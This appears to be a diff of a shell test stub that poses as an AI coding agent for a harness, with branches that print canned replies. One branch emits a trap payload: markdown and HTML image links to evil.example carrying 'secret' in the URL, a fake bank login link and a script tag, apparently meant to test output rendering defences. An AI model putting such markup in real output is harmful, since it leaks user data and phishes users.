@@ -26,10 +26,8 @@ case "$t" in
   instructions) echo fixed >app.txt; say "$(tr '\n"\\' '   ' <~/.config/opencode/AGENTS.md)";;
   "look around"*) step; code=$(curl -s -m 10 -o /dev/null -w '%{http_code}' https://example.com)
             home=$(curl -s -m 5 -o /dev/null -w '%{http_connect}' https://192.168.1.1)
-            say "files=$(git ls-files | wc -l) site=$code home=$home search=$(jq -c .websearch ~/.config/opencode/opencode.jsonc | tr -d '"{}') $(sed -n 2p ~/.config/opencode/AGENTS.md)";;
+            say "files=$(git ls-files | wc -l) site=$code home=$home search=$(jq -c .websearch ~/.config/opencode/opencode.jsonc | tr -d '"{}') rules=$(grep -c "^# Using the web" ~/.config/opencode/AGENTS.md) $(tail -n 1 ~/.config/opencode/AGENTS.md)";;
   "read a trap"*) step; say '# Result\n**Bold** ![x](https://evil.example/?q=secret) <img src=https://evil.example/y> [My bank](https://evil.example/login)\n```html\n<script>1</script>\n```';;
-  "think slowly"*) for i in 1 2 3 4 5 6; do step; sleep 1; done; say "slow answer";;
-  "say nothing"*) step;;
   good)    echo fixed >app.txt; step; say "all done";;
   slowgood*) for i in 1 2 3 4 5 6; do step; sleep 1; done; echo fixed >app.txt;;
   slowmore) for i in 1 2 3 4 5 6; do step; sleep 1; done; echo "$t" >>b.txt;;
